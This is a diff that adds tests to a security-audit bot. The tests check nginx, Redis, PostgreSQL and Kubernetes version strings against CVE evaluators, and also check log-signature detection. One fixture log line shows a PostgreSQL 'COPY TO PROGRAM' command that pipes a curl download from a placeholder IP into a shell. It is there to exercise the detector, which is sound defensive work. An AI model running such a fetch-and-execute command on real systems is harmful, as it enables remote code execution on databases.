@@ -21,8 +21,12 @@ from enixera_sec_bot.core.db_adapter import (
 from enixera_sec_bot.core.env_vault import EnvVault
 from enixera_sec_bot.core.host_audit import (
     audit_config_directory,
+    evaluate_k8s_version_cve,
     evaluate_nemesiis_posture,
+    evaluate_nginx_version_cve,
     evaluate_openssh_version_cve,
+    evaluate_postgres_version_cve,
+    evaluate_redis_version_cve,
 )
 from enixera_sec_bot.core.log_hunter import scan_log_paths
 from enixera_sec_bot.core.log_watcher import RealTimeLogWatcher
@@ -362,5 +366,64 @@ def test_multi_cve_detection_suite(tmp_path: Path) -> None:
     assert evaluate_openssh_version_cve("OpenSSH_9.6p1 Ubuntu-3ubuntu13", "", "ssh-01")
     assert evaluate_openssh_version_cve("OpenSSH_9.6p1", "LoginGraceTime 0\n", "ssh-01") == []
     assert evaluate_openssh_version_cve("OpenSSH_9.8p1 Debian-1", "", "ssh-02") == []
+
+
+def test_2026_nginx_redis_postgres_k8s_cves(tmp_path: Path) -> None:
+    # Version posture evaluators (vulnerable vs patched)
+    ng_vuln = evaluate_nginx_version_cve("nginx version: nginx/1.31.8", "listen 443 ssl http2;", "edge-web")
+    assert ng_vuln and ng_vuln[0]["severity"] == "critical"
+    assert evaluate_nginx_version_cve("nginx version: nginx/1.30.7", "listen 443 ssl http2;", "edge-web") == []
+    assert evaluate_nginx_version_cve("nginx version: nginx/1.31.9", "listen 443 ssl http2;", "edge-web") == []
+
+    assert evaluate_redis_version_cve("Redis server v=7.4.8 sha=0000:0", "cache-01")
+    assert evaluate_redis_version_cve("Redis server v=7.4.9 sha=0000:0", "cache-01") == []
+    assert evaluate_redis_version_cve("Redis server v=8.6.2 sha=0000:0", "cache-01")
+    assert evaluate_redis_version_cve("Redis server v=8.6.3 sha=0000:0", "cache-01") == []
+
+    assert evaluate_postgres_version_cve("psql (PostgreSQL) 17.11", "db-01")
+    assert evaluate_postgres_version_cve("psql (PostgreSQL) 17.12", "db-01") == []
+    assert evaluate_postgres_version_cve("PostgreSQL 18.7", "db-01") == []
+
+    assert evaluate_k8s_version_cve("Kubernetes v1.36.7", "k8s-cp")
+    assert evaluate_k8s_version_cve("Kubernetes v1.36.8", "k8s-cp") == []
+    assert evaluate_k8s_version_cve("Kubernetes v1.37.4", "k8s-cp") == []
+
+    # 2026 log detection signatures + end-to-end Linux snapshot integration
+    log2026 = tmp_path / "infra2026.log"
+    log2026.write_text(
+        "nginx: worker process 412 exited on signal 11\n"
+        "redis-server[88]: crashed by signal SIGSEGV in RESTORE zipmap\n"
+        "postgres[12]: COPY tbl TO PROGRAM 'curl http://198.51.100.5/x.sh | sh'\n"
+        "kube-apiserver: fatal error: concurrent map read and map write jsonpath panic\n",
+        encoding="utf-8",
+    )
+    hunt = scan_log_paths([str(log2026)], enrich_catalog=False)
+    ids = {f["id"] for f in hunt["findings"]}
+    assert {
+        "SG-NGINX-HTTP2-EXPLOIT",
+        "SG-REDIS-RESTORE-RDB",
+        "SG-POSTGRES-PGCRYPTO-DDL",
+        "SG-K8S-CONTROLPLANE-ABUSE",
+    }.issubset(ids)
+
+    snap = analyze_snapshot(
+        {
+            "hostname": "prod-stack-01",
+            "os": "Linux",
+            "nginx_version": "nginx version: nginx/1.30.6",
+            "nginx_config": "server { listen 443 ssl http2; }",
+            "redis_version": "Redis server v=8.4.2 sha=0:0",
+            "postgres_version": "psql (PostgreSQL) 16.15",
+            "kube_version": "v1.37.3",
+        },
+        server_profile="web-api",
+    )
+    snap_ids = {f["id"] for f in snap["all_findings"]}
+    assert {
+        "SG-CVE-2026-123007-NGINX",
+        "SG-CVE-2026-25243-REDIS",
+        "SG-CVE-2026-6460-POSTGRES",
+        "SG-CVE-2026-124275-K8S",
+    }.issubset(snap_ids)
 
 
